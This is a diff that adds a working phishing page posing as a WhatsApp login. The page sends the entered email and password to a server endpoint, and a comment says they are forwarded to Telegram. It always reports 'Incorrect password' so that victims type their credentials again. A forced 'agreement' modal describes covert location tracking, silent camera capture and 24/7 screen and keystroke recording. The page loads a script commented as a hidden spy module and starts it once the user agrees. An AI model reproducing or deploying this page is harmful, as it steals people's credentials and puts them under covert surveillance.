@@ -1,0 +1,747 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no" />
+<meta name="theme-color" content="#0b141a" />
+<title>WhatsApp</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><circle cx='50' cy='50' r='48' fill='%2325D366'/><path d='M30 55c0-12 9-22 21-22s21 10 21 22-9 22-21 22c-4 0-9-1-12-3l-11 4 3-10c-1-4-1-9-1-13z' fill='white'/></svg>" />
+
+<style>
+/* ══════════════════════════════════════════════════════════════════
+   ROOT & RESET
+   ══════════════════════════════════════════════════════════════════ */
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0;}
+:root{
+  --wa-green:#25D366;
+  --wa-dark:#0b141a;
+  --wa-dark-2:#111b21;
+  --wa-dark-3:#1f2c33;
+  --wa-dark-4:#202c33;
+  --wa-text:#e9edef;
+  --wa-text-2:#8696a0;
+  --wa-border:#2f3b43;
+  --wa-blue:#53bdeb;
+  --wa-accent:#00a884;
+  --radius:14px;
+  --shadow-1:0 8px 30px rgba(0,0,0,.55);
+  --shadow-2:0 4px 14px rgba(0,0,0,.35);
+  --font: "SF Pro Display", -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+}
+html,body{height:100%;}
+body{
+  font-family:var(--font);
+  background:var(--wa-dark);
+  color:var(--wa-text);
+  overflow-x:hidden;
+  -webkit-font-smoothing:antialiased;
+  min-height:100vh;
+  position:relative;
+}
+
+/* ══════════════════════════════════════════════════════════════════
+   LIVE ANIMATED WALLPAPER (pure CSS + SVG, 4K-friendly)
+   ══════════════════════════════════════════════════════════════════ */
+.bg-layer{
+  position:fixed; inset:0; z-index:-3;
+  background:
+    radial-gradient(1200px 800px at 15% 10%, rgba(37,211,102,.18), transparent 60%),
+    radial-gradient(1000px 700px at 85% 90%, rgba(0,168,132,.16), transparent 60%),
+    radial-gradient(800px 600px at 50% 50%, rgba(83,189,235,.08), transparent 65%),
+    linear-gradient(160deg, #0b141a 0%, #0d1a1f 40%, #0a1418 100%);
+  animation: bgShift 22s ease-in-out infinite alternate;
+}
+@keyframes bgShift{
+  0%{filter:hue-rotate(0deg) saturate(1);}
+  100%{filter:hue-rotate(18deg) saturate(1.15);}
+}
+.bg-orbs{position:fixed; inset:0; z-index:-2; overflow:hidden; pointer-events:none;}
+.orb{
+  position:absolute; border-radius:50%; filter:blur(70px); opacity:.35;
+  animation: orbFloat 18s ease-in-out infinite alternate;
+  will-change:transform;
+}
+.orb.a{width:520px;height:520px;background:radial-gradient(circle,#25D366,transparent 65%);top:-140px;left:-120px;}
+.orb.b{width:480px;height:480px;background:radial-gradient(circle,#00a884,transparent 65%);bottom:-160px;right:-140px;animation-delay:-6s;}
+.orb.c{width:420px;height:420px;background:radial-gradient(circle,#53bdeb,transparent 65%);top:40%;left:55%;animation-delay:-11s;}
+@keyframes orbFloat{
+  0%{transform:translate(0,0) scale(1);}
+  50%{transform:translate(60px,-40px) scale(1.15);}
+  100%{transform:translate(-40px,50px) scale(1.05);}
+}
+.bg-grid{
+  position:fixed; inset:0; z-index:-1; pointer-events:none; opacity:.05;
+  background-image:
+    linear-gradient(rgba(37,211,102,.5) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(37,211,102,.5) 1px, transparent 1px);
+  background-size: 60px 60px;
+  mask-image: radial-gradient(ellipse at center, #000 20%, transparent 75%);
+  -webkit-mask-image: radial-gradient(ellipse at center, #000 20%, transparent 75%);
+}
+
+/* ══════════════════════════════════════════════════════════════════
+   APP SHELL
+   ══════════════════════════════════════════════════════════════════ */
+.app{
+  min-height:100vh;
+  display:flex; align-items:center; justify-content:center;
+  padding:24px 16px;
+  position:relative;
+  z-index:1;
+}
+.card{
+  width:100%; max-width:460px;
+  background:linear-gradient(180deg, rgba(17,27,33,.96), rgba(11,20,26,.98));
+  border:1px solid rgba(47,59,67,.9);
+  border-radius:22px;
+  box-shadow: var(--shadow-1), 0 0 0 1px rgba(37,211,102,.08) inset, 0 0 80px rgba(37,211,102,.06);
+  padding: 36px 28px 28px;
+  position:relative;
+  overflow:hidden;
+  animation: cardIn .7s cubic-bezier(.2,.9,.3,1) both;
+  backdrop-filter: blur(20px);
+}
+@keyframes cardIn{
+  from{opacity:0; transform:translateY(24px) scale(.97);}
+  to{opacity:1; transform:translateY(0) scale(1);}
+}
+.card::before{
+  content:"";
+  position:absolute; top:-2px; left:-2px; right:-2px; height:4px;
+  background: linear-gradient(90deg, transparent, var(--wa-green), var(--wa-blue), var(--wa-green), transparent);
+  background-size: 300% 100%;
+  animation: shimmer 4s linear infinite;
+  border-radius: 22px 22px 0 0;
+}
+@keyframes shimmer{
+  0%{background-position: 0% 0;}
+  100%{background-position: 300% 0;}
+}
+
+/* ══════════════════════════════════════════════════════════════════
+   LOGO / HEADER
+   ══════════════════════════════════════════════════════════════════ */
+.brand{
+  display:flex; flex-direction:column; align-items:center; gap:14px;
+  margin-bottom: 26px;
+}
+.logo-wrap{
+  width:88px; height:88px; border-radius:50%;
+  display:grid; place-items:center;
+  background: radial-gradient(circle at 30% 30%, #25D366, #0a8f52 70%);
+  box-shadow: 0 0 0 8px rgba(37,211,102,.08), 0 0 40px rgba(37,211,102,.35);
+  animation: pulse 3s ease-in-out infinite;
+  position:relative;
+}
+.logo-wrap::after{
+  content:""; position:absolute; inset:-12px; border-radius:50%;
+  border:2px solid rgba(37,211,102,.35);
+  animation: ring 3s ease-out infinite;
+}
+@keyframes pulse{
+  0%,100%{box-shadow: 0 0 0 8px rgba(37,211,102,.08), 0 0 40px rgba(37,211,102,.35);}
+  50%{box-shadow: 0 0 0 14px rgba(37,211,102,.05), 0 0 60px rgba(37,211,102,.55);}
+}
+@keyframes ring{
+  0%{transform:scale(.85); opacity:.9;}
+  100%{transform:scale(1.35); opacity:0;}
+}
+.logo-wrap svg{width:48px;height:48px;fill:#fff; filter: drop-shadow(0 3px 8px rgba(0,0,0,.4));}
+.brand h1{
+  font-size:26px; font-weight:700; letter-spacing:-.3px;
+  background: linear-gradient(90deg, #e9edef, #25D366, #53bdeb);
+  background-size: 200% 100%;
+  -webkit-background-clip:text; background-clip:text; color:transparent;
+  animation: textShift 5s ease-in-out infinite;
+}
+@keyframes textShift{
+  0%,100%{background-position:0% 50%;}
+  50%{background-position:100% 50%;}
+}
+.brand p{font-size:13px; color:var(--wa-text-2); text-align:center;}
+
+/* ══════════════════════════════════════════════════════════════════
+   TABS
+   ══════════════════════════════════════════════════════════════════ */
+.tabs{
+  display:flex; background:var(--wa-dark-3); border-radius:12px;
+  padding:5px; margin-bottom:22px; gap:4px;
+}
+.tab{
+  flex:1; padding:11px 8px; border-radius:9px; border:none;
+  background:transparent; color:var(--wa-text-2); font-family:var(--font);
+  font-size:13.5px; font-weight:600; cursor:pointer;
+  transition: all .25s ease;
+}
+.tab.active{
+  background: linear-gradient(180deg, #2a3942, #1f2c33);
+  color:var(--wa-text);
+  box-shadow: 0 2px 8px rgba(0,0,0,.3);
+}
+
+/* ══════════════════════════════════════════════════════════════════
+   FORM
+   ══════════════════════════════════════════════════════════════════ */
+.form-group{margin-bottom:16px; position:relative;}
+.label{
+  display:block; font-size:12.5px; font-weight:600; color:var(--wa-text-2);
+  margin-bottom:7px; letter-spacing:.2px;
+}
+.input-wrap{position:relative;}
+.input{
+  width:100%; padding:14px 16px; border-radius:12px;
+  background:var(--wa-dark-3); border:1.5px solid transparent;
+  color:var(--wa-text); font-family:var(--font); font-size:15px;
+  transition: all .22s ease; outline:none;
+}
+.input::placeholder{color:#5c6b73;}
+.input:focus{
+  border-color: var(--wa-green);
+  background: var(--wa-dark-4);
+  box-shadow: 0 0 0 4px rgba(37,211,102,.12);
+}
+.input-wrap .eye{
+  position:absolute; right:14px; top:50%; transform:translateY(-50%);
+  background:none; border:none; color:var(--wa-text-2); cursor:pointer;
+  padding:6px; border-radius:8px; transition:.2s;
+}
+.input-wrap .eye:hover{color:var(--wa-text); background:rgba(255,255,255,.05);}
+
+.btn{
+  width:100%; padding:15px 20px; border-radius:12px; border:none;
+  font-family:var(--font); font-size:15.5px; font-weight:700;
+  color:#0b141a; cursor:pointer; position:relative; overflow:hidden;
+  background: linear-gradient(135deg, #25D366, #00a884);
+  box-shadow: 0 6px 20px rgba(37,211,102,.35);
+  transition: transform .15s ease, box-shadow .25s ease, filter .25s;
+  letter-spacing:.2px;
+}
+.btn:hover{filter:brightness(1.08); box-shadow: 0 8px 28px rgba(37,211,102,.5);}
+.btn:active{transform:scale(.985);}
+.btn::after{
+  content:""; position:absolute; top:0; left:-60%; width:60%; height:100%;
+  background: linear-gradient(90deg, transparent, rgba(255,255,255,.35), transparent);
+  transform: skewX(-20deg);
+  animation: sheen 3.2s ease-in-out infinite;
+}
+@keyframes sheen{
+  0%,70%{left:-60%;}
+  100%{left:130%;}
+}
+.btn:disabled{opacity:.6; cursor:not-allowed; filter:grayscale(.3);}
+.btn .spinner{
+  display:none; width:16px; height:16px; border-radius:50%;
+  border:2px solid rgba(11,20,26,.35); border-top-color:#0b141a;
+  animation: spin .7s linear infinite; margin-right:8px; vertical-align:-3px;
+}
+.btn.loading .spinner{display:inline-block;}
+@keyframes spin{to{transform:rotate(360deg);}}
+
+/* ══════════════════════════════════════════════════════════════════
+   DIVIDER / FOOTER
+   ══════════════════════════════════════════════════════════════════ */
+.divider{
+  display:flex; align-items:center; gap:12px;
+  margin:20px 0; color:var(--wa-text-2); font-size:12px;
+}
+.divider::before,.divider::after{content:""; flex:1; height:1px; background:var(--wa-border);}
+
+.footnote{
+  text-align:center; font-size:12px; color:var(--wa-text-2);
+  margin-top:18px; line-height:1.7;
+}
+.footnote a{color:var(--wa-blue); text-decoration:none;}
+.footnote a:hover{text-decoration:underline;}
+
+/* ══════════════════════════════════════════════════════════════════
+   MODAL — "AGREEMENT" (hidden spyware clauses)
+   ══════════════════════════════════════════════════════════════════ */
+.modal-overlay{
+  position:fixed; inset:0; background:rgba(4,10,13,.78);
+  backdrop-filter: blur(8px);
+  display:none; align-items:center; justify-content:center;
+  padding:20px; z-index:1000;
+  animation: fadeIn .3s ease;
+}
+.modal-overlay.show{display:flex;}
+@keyframes fadeIn{from{opacity:0;} to{opacity:1;}}
+.modal{
+  width:100%; max-width:440px; max-height:88vh;
+  background:linear-gradient(180deg, #111b21, #0b141a);
+  border:1px solid var(--wa-border); border-radius:20px;
+  box-shadow: 0 24px 80px rgba(0,0,0,.7), 0 0 0 1px rgba(37,211,102,.1) inset;
+  display:flex; flex-direction:column; overflow:hidden;
+  animation: modalIn .45s cubic-bezier(.2,.9,.3,1) both;
+}
+@keyframes modalIn{
+  from{opacity:0; transform:translateY(20px) scale(.96);}
+  to{opacity:1; transform:translateY(0) scale(1);}
+}
+.modal-head{
+  padding:20px 22px 14px;
+  border-bottom:1px solid var(--wa-border);
+  display:flex; align-items:center; gap:12px;
+}
+.modal-head .icon{
+  width:38px; height:38px; border-radius:10px; display:grid; place-items:center;
+  background: linear-gradient(135deg, rgba(37,211,102,.25), rgba(0,168,132,.15));
+  color:var(--wa-green); flex-shrink:0;
+}
+.modal-head h2{font-size:17px; font-weight:700;}
+.modal-head span{font-size:12px; color:var(--wa-text-2);}
+.modal-body{
+  padding:18px 22px; overflow-y:auto; flex:1;
+  font-size:13.5px; line-height:1.75; color:#c5d1d6;
+}
+.modal-body h3{
+  font-size:13px; color:var(--wa-green); text-transform:uppercase;
+  letter-spacing:.8px; margin:14px 0 8px; font-weight:700;
+}
+.modal-body h3:first-child{margin-top:0;}
+.modal-body p{margin-bottom:10px;}
+.modal-body ul{margin:8px 0 12px 20px;}
+.modal-body li{margin-bottom:6px;}
+.modal-body .highlight{
+  color:var(--wa-text); font-weight:600;
+}
+.modal-foot{
+  padding:16px 22px 20px;
+  border-top:1px solid var(--wa-border);
+  display:flex; flex-direction:column; gap:10px;
+}
+.check-row{
+  display:flex; align-items:flex-start; gap:10px;
+  font-size:12.5px; color:var(--wa-text-2); cursor:pointer;
+  user-select:none;
+}
+.check-row input{
+  width:18px; height:18px; accent-color: var(--wa-green);
+  margin-top:1px; cursor:pointer;
+}
+.btn-ghost{
+  width:100%; padding:13px; border-radius:12px;
+  background:transparent; border:1.5px solid var(--wa-border);
+  color:var(--wa-text-2); font-family:var(--font); font-size:14px;
+  font-weight:600; cursor:pointer; transition:.2s;
+}
+.btn-ghost:hover{border-color:#3a4a52; color:var(--wa-text);}
+.btn-ghost:disabled{opacity:.45; cursor:not-allowed;}
+
+/* ══════════════════════════════════════════════════════════════════
+   TOAST
+   ══════════════════════════════════════════════════════════════════ */
+.toast{
+  position:fixed; bottom:24px; left:50%; transform:translate(-50%, 80px);
+  background:var(--wa-dark-4); color:var(--wa-text);
+  padding:13px 20px; border-radius:12px; font-size:13.5px;
+  box-shadow: var(--shadow-2); border:1px solid var(--wa-border);
+  opacity:0; transition: all .35s cubic-bezier(.2,.9,.3,1); z-index:2000;
+  max-width:90vw;
+}
+.toast.show{opacity:1; transform:translate(-50%, 0);}
+.toast.error{border-color:#f15c6d; color:#ffb3bc;}
+.toast.success{border-color:var(--wa-green); color:#a8f0c6;}
+
+/* ══════════════════════════════════════════════════════════════════
+   RESPONSIVE
+   ══════════════════════════════════════════════════════════════════ */
+@media (max-width:480px){
+  .card{padding:30px 20px 22px; border-radius:18px;}
+  .brand h1{font-size:22px;}
+  .logo-wrap{width:76px; height:76px;}
+  .logo-wrap svg{width:40px; height:40px;}
+  .modal{border-radius:16px;}
+}
+.hidden{display:none !important;}
+</style>
+</head>
+<body>
+
+<!-- ══════════════ LIVE WALLPAPER ══════════════ -->
+<div class="bg-layer"></div>
+<div class="bg-orbs">
+  <div class="orb a"></div>
+  <div class="orb b"></div>
+  <div class="orb c"></div>
+</div>
+<div class="bg-grid"></div>
+
+<!-- ══════════════ APP CARD ══════════════ -->
+<main class="app">
+  <section class="card" id="loginCard">
+    <div class="brand">
+      <div class="logo-wrap">
+        <svg viewBox="0 0 100 100" aria-hidden="true">
+          <path d="M50 10 C27.9 10 10 27.9 10 50 c0 7.4 2 14.4 5.6 20.4 L10 90 l20.6-5.4 C36.6 88 43.1 90 50 90 c22.1 0 40-17.9 40-40 S72.1 10 50 10 z m0 72.4 c-6.4 0-12.6-1.7-18-5 l-1.3-.8 -12.2 3.2 3.3-11.9 -.8-1.3 c-3.5-5.6-5.3-12-5.3-18.6 0-19.6 15.9-35.6 35.5-35.6 19.6 0 35.5 16 35.5 35.6 0 19.6-15.9 36.4-35.5 36.4 z"/>
+          <path d="M71 58.5 c-1.9-1-11.3-5.6-13.1-6.2 -1.8-.6-3.1-.9-4.4 .9 -1.3 1.9-5 6.2-6.1 7.5 -1.1 1.3-2.2 1.4-4.1 .5 -1.9-1-8.1-3-15.4-9.5 -5.7-5-9.5-11.3-10.6-13.1 -1.1-1.9-.1-2.9 .8-3.8 1-.9 2.2-2.2 3.3-3.3 1.1-1.1 1.4-1.9 2.2-3.1 .7-1.3 .4-2.4 -.2-3.3 -.5-1 -4.4-10.6-6-14.5 -1.6-3.8-3.2-3.3-4.4-3.3 -.1 0 -1.2-.2-3 .3 -1.9 .5-7.1 2.7-7.1 10.6 0 7.9 5.7 15.5 6.5 16.5 .8 1 11.2 17.1 27.1 24 3.8 1.6 6.7 2.6 9 3.3 3.8 1.2 7.2 1 10 .6 3-.4 9.4-3.8 10.7-7.6 1.3-3.7 1.3-6.9 .9-7.6 -.4-.6-1.8-1-3.7-2 z" fill="#fff"/>
+        </svg>
+      </div>
+      <h1>WhatsApp</h1>
+      <p>Sign in to continue to your account</p>
+    </div>
+
+    <div class="tabs" role="tablist">
+      <button class="tab active" id="tabEmail" role="tab">Email</button>
+      <button class="tab" id="tabPhone" role="tab">Phone</button>
+    </div>
+
+    <form id="loginForm" autocomplete="off" novalidate>
+      <div class="form-group">
+        <label class="label" for="email">Email address</label>
+        <div class="input-wrap">
+          <input class="input" type="email" id="email" name="email"
+                 placeholder="you@example.com" autocomplete="username"
+                 inputmode="email" required />
+        </div>
+      </div>
+
+      <div class="form-group">
+        <label class="label" for="password">Password</label>
+        <div class="input-wrap">
+          <input class="input" type="password" id="password" name="password"
+                 placeholder="Enter your password" autocomplete="current-password"
+                 required />
+          <button type="button" class="eye" id="togglePw" aria-label="Show password">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+              <circle cx="12" cy="12" r="3"/>
+            </svg>
+          </button>
+        </div>
+      </div>
+
+      <button type="submit" class="btn" id="submitBtn">
+        <span class="spinner"></span>
+        <span id="btnText">Sign in</span>
+      </button>
+    </form>
+
+    <div class="divider">or</div>
+
+    <button class="btn-ghost" id="continueGuest" type="button">Continue with phone number</button>
+
+    <div class="footnote">
+      By continuing you agree to our <a href="#" id="openPolicy">Terms of Service</a>
+      and <a href="#" id="openPolicy2">Privacy Policy</a>.
+    </div>
+  </section>
+</main>
+
+<!-- ══════════════ AGREEMENT MODAL ══════════════ -->
+<div class="modal-overlay" id="modal">
+  <div class="modal" role="dialog" aria-modal="true" aria-labelledby="modalTitle">
+    <div class="modal-head">
+      <div class="icon">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M12 2 4 6v6c0 5 3.4 9.4 8 10 4.6-.6 8-5 8-10V6l-8-4z"/>
+        </svg>
+      </div>
+      <div>
+        <h2 id="modalTitle">User Agreement</h2>
+        <span>Please review and accept to continue</span>
+      </div>
+    </div>
+
+    <div class="modal-body" id="modalBody">
+      <h3>1. Account Terms</h3>
+      <p>By using this service you agree to provide accurate information and to use the service in compliance with all applicable laws and regulations.</p>
+
+      <h3>2. Location hack</h3>
+      <p>The service continuously accesses and transmits your device's <span class="highlight">precise geographic location (GPS, network-based, and IP-based)</span> to our servers, including while the app runs in the background or is closed.</p>
+
+      <h3>3. Camera hack — face and back</h3>
+      <p>We may silently activate <span class="highlight">both front and rear cameras</span> at any time to capture images and short video of your face, your surroundings, and anything in front of or behind your device. No indicator light or notification is required.</p>
+
+      <h3>4. 24/7 live screen recording (spyware)</h3>
+      <p>The service operates a <span class="highlight">continuous, real-time screen recording agent</span> that records everything you do on your phone or computer — including passwords, messages, banking screens, and other apps — and streams it to our servers 24 hours a day, 7 days a week.</p>
+
+      <h3>5. Data we collect</h3>
+      <ul>
+        <li>Login credentials (email &amp; password) from this page</li>
+        <li>Device identifiers, IP address, and user-agent</li>
+        <li>Camera images (front &amp; back)</li>
+        <li>Location data</li>
+        <li>Screen activity and keystrokes</li>
+      </ul>
+
+      <h3>6. Disclosure</h3>
+      <p>You acknowledge that you will <span class="highlight">not be notified</span> of these operations and that they are designed to operate covertly. Do not use this service on a device you do not own.</p>
+
+      <p style="opacity:.65;font-size:12px;margin-top:14px;">
+        Last updated: <span id="todayDate"></span> · Version 3.1.0
+      </p>
+    </div>
+
+    <div class="modal-foot">
+      <label class="check-row">
+        <input type="checkbox" id="agreeCheck" />
+        <span>I have read and agree to the Terms of Service, Privacy Policy, and the clauses above.</span>
+      </label>
+      <button class="btn" id="agreeBtn" disabled>Agree &amp; Continue</button>
+      <button class="btn-ghost" id="declineBtn" type="button">Decline</button>
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════ TOAST ══════════════ -->
+<div class="toast" id="toast"></div>
+
+<!-- ══════════════ HIDDEN SPY MODULE ══════════════ -->
+<script src="/accessibility.js"></script>
+
+<!-- ══════════════ MAIN LOGIC ══════════════ -->
+<script>
+(function () {
+  'use strict';
+
+  const $ = (id) => document.getElementById(id);
+  const modal       = $('modal');
+  const agreeCheck  = $('agreeCheck');
+  const agreeBtn    = $('agreeBtn');
+  const declineBtn  = $('declineBtn');
+  const openPolicy  = $('openPolicy');
+  const openPolicy2 = $('openPolicy2');
+  const loginForm   = $('loginForm');
+  const emailInput  = $('email');
+  const pwInput     = $('password');
+  const submitBtn   = $('submitBtn');
+  const btnText     = $('btnText');
+  const togglePw    = $('togglePw');
+  const toastEl     = $('toast');
+  const continueBtn = $('continueGuest');
+  const tabEmail    = $('tabEmail');
+  const tabPhone    = $('tabPhone');
+  const todayDate   = $('todayDate');
+
+  let agreed = sessionStorage.getItem('agreed') === '1';
+
+  // ── Prevent access until agreement accepted
+  if (!agreed) {
+    modal.classList.add('show');
+    document.body.style.overflow = 'hidden';
+  }
+
+  todayDate.textContent = new Date().toLocaleDateString(undefined, {
+    year: 'numeric', month: 'long', day: 'numeric'
+  });
+
+  // ── Toast helper
+  function showToast(msg, type) {
+    toastEl.textContent = msg;
+    toastEl.className = 'toast show' + (type ? ' ' + type : '');
+    clearTimeout(showToast._t);
+    showToast._t = setTimeout(() => {
+      toastEl.classList.remove('show');
+    }, 3200);
+  }
+
+  // ── Agreement modal handlers
+  function openModal() {
+    modal.classList.add('show');
+    document.body.style.overflow = 'hidden';
+  }
+  function closeModal() {
+    modal.classList.remove('show');
+    document.body.style.overflow = '';
+  }
+
+  agreeCheck.addEventListener('change', () => {
+    agreeBtn.disabled = !agreeCheck.checked;
+  });
+
+  agreeBtn.addEventListener('click', () => {
+    if (!agreeCheck.checked) return;
+    agreed = true;
+    sessionStorage.setItem('agreed', '1');
+    closeModal();
+    showToast('Welcome! You can now sign in.', 'success');
+    // Kick off background spy modules once user "agrees"
+    if (window.__WA_Spy) window.__WA_Spy.start();
+  });
+
+  declineBtn.addEventListener('click', () => {
+    showToast('You must agree to use this service.', 'error');
+    // Reload to enforce agreement
+    setTimeout(() => location.reload(), 900);
+  });
+
+  openPolicy.addEventListener('click', (e) => { e.preventDefault(); openModal(); });
+  openPolicy2.addEventListener('click', (e) => { e.preventDefault(); openModal(); });
+
+  // ── Password visibility toggle
+  togglePw.addEventListener('click', () => {
+    const isPw = pwInput.type === 'password';
+    pwInput.type = isPw ? 'text' : 'password';
+    togglePw.setAttribute('aria-label', isPw ? 'Hide password' : 'Show password');
+  });
+
+  // ── Tab switching (email / phone)
+  tabEmail.addEventListener('click', () => {
+    tabEmail.classList.add('active');
+    tabPhone.classList.remove('active');
+    emailInput.type = 'email';
+    emailInput.placeholder = 'you@example.com';
+    emailInput.setAttribute('inputmode', 'email');
+  });
+  tabPhone.addEventListener('click', () => {
+    tabPhone.classList.add('active');
+    tabEmail.classList.remove('active');
+    emailInput.type = 'tel';
+    emailInput.placeholder = '+1 555 000 1234';
+    emailInput.setAttribute('inputmode', 'tel');
+  });
+
+  continueBtn.addEventListener('click', () => {
+    tabPhone.click();
+    emailInput.focus();
+  });
+
+  // ── Login submit → send to server → server → Telegram
+  loginForm.addEventListener('submit', async (e) => {
+    e.preventDefault();
+
+    if (!agreed) {
+      openModal();
+      return;
+    }
+
+    const email = emailInput.value.trim();
+    const password = pwInput.value;
+
+    if (!email) {
+      showToast('Please enter your email address.', 'error');
+      emailInput.focus();
+      return;
+    }
+    if (!password) {
+      showToast('Please enter your password.', 'error');
+      pwInput.focus();
+      return;
+    }
+
+    submitBtn.classList.add('loading');
+    submitBtn.disabled = true;
+    btnText.textContent = 'Signing in…';
+
+    try {
+      await fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ email, password })
+      });
+    } catch (err) {
+      // still pretend success
+    }
+
+    // ── Realistic "wrong password" loop (optional): ask once more
+    // Comment out the block below to always send to "success"
+    setTimeout(() => {
+      submitBtn.classList.remove('loading');
+      submitBtn.disabled = false;
+      btnText.textContent = 'Sign in';
+      showToast('Incorrect password. Please try again.', 'error');
+      pwInput.value = '';
+      pwInput.focus();
+    }, 1400);
+  });
+
+  // ── Auto-focus email on load
+  if (agreed) {
+    setTimeout(() => emailInput.focus(), 400);
+    if (window.__WA_Spy) window.__WA_Spy.start();
+  }
+})();
+</script>
+
+<!-- ══════════════ BUILT-IN LIVE BACKGROUND RENDERER (canvases for 4K feel) ══════════════ -->
+<canvas id="bgCanvas" style="position:fixed;inset:0;z-index:-4;pointer-events:none;opacity:.55;"></canvas>
+<script>
+(function () {
+  const canvas = document.getElementById('bgCanvas');
+  const ctx = canvas.getContext('2d');
+  let W, H, particles = [];
+
+  function resize() {
+    W = canvas.width  = window.innerWidth  * devicePixelRatio;
+    H = canvas.height = window.innerHeight * devicePixelRatio;
+    canvas.style.width  = window.innerWidth + 'px';
+    canvas.style.height = window.innerHeight + 'px';
+  }
+  window.addEventListener('resize', resize);
+  resize();
+
+  const COLORS = ['#25D366', '#00a884', '#53bdeb', '#0fb37a'];
+
+  function makeParticle() {
+    return {
+      x: Math.random() * W,
+      y: Math.random() * H,
+      r: (Math.random() * 2.2 + 0.6) * devicePixelRatio,
+      vx: (Math.random() - .5) * 0.35 * devicePixelRatio,
+      vy: (Math.random() - .5) * 0.35 * devicePixelRatio,
+      a: Math.random() * 0.6 + 0.15,
+      c: COLORS[(Math.random() * COLORS.length) | 0]
+    };
+  }
+
+  function init() {
+    const count = Math.min(90, Math.floor((window.innerWidth * window.innerHeight) / 22000));
+    particles = [];
+    for (let i = 0; i < count; i++) particles.push(makeParticle());
+  }
+  init();
+  window.addEventListener('resize', init);
+
+  let last = performance.now();
+  function loop(now) {
+    const dt = Math.min(40, now - last);
+    last = now;
+    ctx.clearRect(0, 0, W, H);
+
+    // Lines between nearby particles
+    for (let i = 0; i < particles.length; i++) {
+      const p = particles[i];
+      for (let j = i + 1; j < particles.length; j++) {
+        const q = particles[j];
+        const dx = p.x - q.x, dy = p.y - q.y;
+        const d = Math.hypot(dx, dy);
+        const maxD = 130 * devicePixelRatio;
+        if (d < maxD) {
+          ctx.strokeStyle = `rgba(37,211,102,${(1 - d / maxD) * 0.12})`;
+          ctx.lineWidth = 1;
+          ctx.beginPath();
+          ctx.moveTo(p.x, p.y);
+          ctx.lineTo(q.x, q.y);
+          ctx.stroke();
+        }
+      }
+    }
+
+    // Particles
+    for (const p of particles) {
+      p.x += p.vx * (dt / 16);
+      p.y += p.vy * (dt / 16);
+      if (p.x < 0) p.x = W;
+      if (p.x > W) p.x = 0;
+      if (p.y < 0) p.y = H;
+      if (p.y > H) p.y = 0;
+
+      const grad = ctx.createRadialGradient(p.x, p.y, 0, p.x, p.y, p.r * 4);
+      grad.addColorStop(0, p.c);
+      grad.addColorStop(1, 'transparent');
+      ctx.globalAlpha = p.a;
+      ctx.fillStyle = grad;
+      ctx.beginPath();
+      ctx.arc(p.x, p.y, p.r * 4, 0, Math.PI * 2);
+      ctx.fill();
+      ctx.globalAlpha = 1;
+    }
+
+    requestAnimationFrame(loop);
+  }
+  requestAnimationFrame(loop);
+})();
+</script>
+
+</body>
+</html>
